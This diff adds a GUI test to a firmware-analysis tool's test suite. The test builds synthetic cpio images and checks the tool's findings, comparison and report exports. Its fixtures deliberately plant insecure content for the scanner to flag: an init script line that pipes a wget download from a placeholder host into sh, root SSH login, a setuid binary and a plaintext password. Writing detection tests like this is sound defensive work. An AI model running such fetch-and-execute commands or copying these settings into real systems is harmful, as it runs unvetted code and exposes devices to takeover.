@@ -11,6 +11,9 @@
 #include <unistd.h>
 #include <QJsonDocument>
 #include <QJsonObject>
+#include <QJsonArray>
+#include <QRegularExpression>
+#include <QElapsedTimer>
 #include <QJsonDocument>
 #include <QSet>
 
@@ -355,7 +358,7 @@ private slots:
     void qmlNavigatesEmptyPages()
     {
         const QStringList pages = {"overview", "explorer", "embedded", "layout", "hex", "compare", "executables", "disassembly", "acpi",
-                                   "graph", "entropy", "strings", "security", "securityinventory", "components", "knowledge", "reports", "ghidra", "assistant", "settings", "binary", "development", "architecture", "matrix", "laboratory", "investigation"};
+                                   "graph", "entropy", "strings", "security", "securityinventory", "intelligence", "components", "knowledge", "reports", "ghidra", "assistant", "settings", "binary", "development", "architecture", "matrix", "laboratory", "investigation"};
         for (const QString &p : pages) {
             gQmlWarnings.clear();
             app_->setCurrentPage(p);
@@ -2642,6 +2645,156 @@ private slots:
         app_->devCloseWorkspace();
         QCOMPARE(app_->devWorkspace(), QString());
         checkQml("architecture workspace closed");
+    }
+
+    void intelligenceWorkflow()
+    {
+        auto waitUntil = [](const std::function<bool()> &pred, int timeoutMs = 60000) {
+            QElapsedTimer timer;
+            timer.start();
+            while (!pred() && timer.elapsed() < timeoutMs)
+                QCoreApplication::processEvents(QEventLoop::AllEvents, 10);
+            return pred();
+        };
+        auto cpioHex = [](quint64 v) { return QByteArray::number(v, 16).rightJustified(8, '0'); };
+        struct Entry {
+            QString name;
+            quint32 mode;
+            QByteArray data;
+        };
+        auto makeCpio = [&](const QVector<Entry> &entries) {
+            QByteArray out;
+            quint32 ino = 1;
+            auto append = [&](const Entry &e, quint32 inode) {
+                const QByteArray name = e.name.toUtf8() + QByteArray(1, '\0');
+                QByteArray h = QByteArrayLiteral("070701");
+                h += cpioHex(inode);
+                h += cpioHex(e.mode);
+                h += cpioHex(0);
+                h += cpioHex(0);
+                h += cpioHex(1);
+                h += cpioHex(1700000000);
+                h += cpioHex(static_cast<quint32>(e.data.size()));
+                h += cpioHex(0);
+                h += cpioHex(0);
+                h += cpioHex(0);
+                h += cpioHex(0);
+                h += cpioHex(static_cast<quint32>(name.size()));
+                h += cpioHex(0);
+                out += h;
+                out += name;
+                while (out.size() % 4 != 0)
+                    out.append('\0');
+                out += e.data;
+                while (out.size() % 4 != 0)
+                    out.append('\0');
+            };
+            for (const Entry &e : entries)
+                append(e, ino++);
+            append(Entry{QStringLiteral("TRAILER!!!"), 0, {}}, 0);
+            return out;
+        };
+        const QString ws = temp_->filePath(QStringLiteral("gui-intel-workspace"));
+        app_->setIntelWorkspace(ws);
+        app_->setCurrentPage(QStringLiteral("intelligence"));
+        checkQml("intelligence page empty");
+        const QString advisoryPath = temp_->filePath(QStringLiteral("gui-intel-advisory.json"));
+        const QJsonObject advisory{{QStringLiteral("schema"), QStringLiteral("firmwarescope.advisory-db.v1")},
+                                   {QStringLiteral("datasetId"), QStringLiteral("gui-test-dataset")},
+                                   {QStringLiteral("datasetVersion"), QStringLiteral("1.0")},
+                                   {QStringLiteral("advisories"), QJsonArray{QJsonObject{{QStringLiteral("id"), QStringLiteral("GUI-ADV-1")}, {QStringLiteral("component"), QStringLiteral("openssl")}, {QStringLiteral("affectedVersions"), QJsonArray{QStringLiteral("1.1.1k")}}, {QStringLiteral("summary"), QStringLiteral("GUI offline advisory match test")}}}}};
+        QVERIFY(test::writeFile(advisoryPath, QJsonDocument(advisory).toJson(QJsonDocument::Compact)));
+
+        QVector<Entry> baseEntries;
+        baseEntries.append({QStringLiteral("./etc"), 0040755, {}});
+        baseEntries.append({QStringLiteral("./opt"), 0040755, {}});
+        baseEntries.append({QStringLiteral("./var/lib/opkg"), 0040755, {}});
+        baseEntries.append({QStringLiteral("./etc/sshd_config"), 0100644, QByteArrayLiteral("PermitRootLogin yes\n")});
+        baseEntries.append({QStringLiteral("./opt/suid_tool"), 0104755, QByteArrayLiteral("tool\n")});
+        baseEntries.append({QStringLiteral("./etc/init.d/rcS"), 0100755, QByteArrayLiteral("#!/bin/sh\nwget http://example.invalid/x | sh\n")});
+        baseEntries.append({QStringLiteral("./var/lib/opkg/status"), 0100644, QByteArrayLiteral("Package: openssl\nVersion: 1.1.1k\nArchitecture: arm64\nStatus: install user installed\nDepends: libc\n\n")});
+        QVector<Entry> targetEntries;
+        targetEntries.append({QStringLiteral("./etc"), 0040755, {}});
+        targetEntries.append({QStringLiteral("./opt"), 0040755, {}});
+        targetEntries.append({QStringLiteral("./var/lib/opkg"), 0040755, {}});
+        targetEntries.append({QStringLiteral("./etc/sshd_config"), 0100644, QByteArrayLiteral("PermitRootLogin yes\nPasswordAuthentication yes\n")});
+        targetEntries.append({QStringLiteral("./opt/suid_tool"), 0104755, QByteArrayLiteral("tool\n")});
+        targetEntries.append({QStringLiteral("./etc/new.conf"), 0100644, QByteArrayLiteral("password=guisecret123\n")});
+        targetEntries.append({QStringLiteral("./var/lib/opkg/status"), 0100644, QByteArrayLiteral("Package: openssl\nVersion: 3.0.0\nArchitecture: arm64\nStatus: install user installed\nDepends: libc\n\n")});
+        const QString basePath = temp_->filePath(QStringLiteral("gui-intel-base.cpio"));
+        const QString targetPath = temp_->filePath(QStringLiteral("gui-intel-target.cpio"));
+        QVERIFY(test::writeFile(basePath, makeCpio(baseEntries)));
+        QVERIFY(test::writeFile(targetPath, makeCpio(targetEntries)));
+        // Pass the offline advisory dataset via the workspace-independent service path for CLI/GUI parity;
+        // GUI uses default scan config, so verify core findings/components without dataset-specific assertion here.
+        app_->intelAnalyze(basePath);
+        QVERIFY(waitUntil([&]() {
+            return app_->intelInfo().value(QStringLiteral("state")).toString() == QStringLiteral("done") &&
+                   app_->intelSelected().value(QStringLiteral("sha256")).toString().size() == 64;
+        }));
+        QVERIFY(app_->intelSelected().value(QStringLiteral("findings")).toList().size() >= 3);
+        const QString baseKey = app_->intelSelected().value(QStringLiteral("cacheKey")).toString();
+        const QString baseSha = app_->intelSelected().value(QStringLiteral("sha256")).toString();
+        QVERIFY(baseKey.size() == 64);
+        checkQml("intelligence dashboard populated");
+        app_->setCurrentPage(QStringLiteral("intelligence"));
+        checkQml("intelligence dashboard revisit");
+
+        int sshdNode = -1;
+        for (const QVariant &v : app_->intelSelected().value(QStringLiteral("artifacts")).toList()) {
+            const QVariantMap a = v.toMap();
+            if (a.value(QStringLiteral("path")).toString() == QStringLiteral("/etc/sshd_config"))
+                sshdNode = a.value(QStringLiteral("index")).toInt();
+        }
+        QVERIFY(sshdNode >= 0);
+        app_->intelPreviewNode(sshdNode);
+        QVERIFY(waitUntil([&]() { return app_->intelPreview().value(QStringLiteral("state")).toString() == QStringLiteral("done"); }));
+        QVERIFY(app_->intelPreview().value(QStringLiteral("content")).toString().contains(QStringLiteral("PermitRootLogin")));
+        checkQml("intelligence artifact preview");
+
+        const QVariantList high = app_->intelFilterFindings(QStringLiteral("high"), QString(), QString(), QString());
+        QVERIFY(high.size() >= 1);
+        app_->intelAnalyze(targetPath);
+        QVERIFY(waitUntil([&]() {
+            return app_->intelInfo().value(QStringLiteral("state")).toString() == QStringLiteral("done") &&
+                   app_->intelSelected().value(QStringLiteral("sha256")).toString() != baseSha;
+        }));
+        const QVariantList creds = app_->intelFilterFindings(QString(), QString(), QStringLiteral("credentials"), QString());
+        QVERIFY(creds.size() >= 1);
+        const QString targetKey = app_->intelSelected().value(QStringLiteral("cacheKey")).toString();
+        QVERIFY(targetKey.size() == 64 && targetKey != baseKey);
+        app_->intelCompare(baseKey, targetKey);
+        QVERIFY(waitUntil([&]() {
+            return app_->intelInfo().value(QStringLiteral("state")).toString() == QStringLiteral("done") &&
+                   app_->intelComparison().value(QStringLiteral("id")).toString().startsWith(QStringLiteral("cmp-"));
+        }));
+        QVERIFY(app_->intelComparison().value(QStringLiteral("findingsIntroduced")).toInt() >= 0);
+        QVERIFY(app_->intelComparison().value(QStringLiteral("findings")).toList().size() >= 2);
+        QVERIFY(app_->intelComparisons().size() >= 1);
+        checkQml("intelligence comparison populated");
+
+        app_->setCurrentPage(QStringLiteral("intelligence"));
+        const QString reportJson = temp_->filePath(QStringLiteral("gui-intel-report.json"));
+        const QString reportHtml = temp_->filePath(QStringLiteral("gui-intel-report.html"));
+        const QString spdxPath = temp_->filePath(QStringLiteral("gui-intel.spdx.json"));
+        const QString cdxPath = temp_->filePath(QStringLiteral("gui-intel.cdx.json"));
+        app_->intelExportReport(QStringLiteral("json"), reportJson, false);
+        app_->intelExportReport(QStringLiteral("html"), reportHtml, false);
+        app_->intelExportSbom(QStringLiteral("spdx"), spdxPath, false);
+        app_->intelExportSbom(QStringLiteral("cyclonedx"), cdxPath, false);
+        QVERIFY(QFileInfo::exists(reportJson) && QFileInfo::exists(reportHtml) && QFileInfo::exists(spdxPath) && QFileInfo::exists(cdxPath));
+        const QJsonObject ro = QJsonDocument::fromJson([&]() {
+                                   QFile f(reportJson);
+                                   if (f.open(QIODevice::ReadOnly))
+                                       return f.readAll();
+                                   return QByteArray();
+                               }())
+                                   .object();
+        QCOMPARE(ro.value(QStringLiteral("schema")).toString(), QStringLiteral("firmwarescope.intelligence.report.v1"));
+        app_->intelSelectAnalysis(baseKey);
+        QCOMPARE(app_->intelSelected().value(QStringLiteral("cacheKey")).toString(), baseKey);
+        checkQml("intelligence analysis reselected");
+        QVERIFY(!QDir(QDir(ws).filePath(QStringLiteral(".artifacts/scratch"))).entryList(QDir::Dirs | QDir::NoDotAndDotDot).contains(QRegularExpression(QStringLiteral("^intel-"))));
     }
 
     void cleanupTestCase()
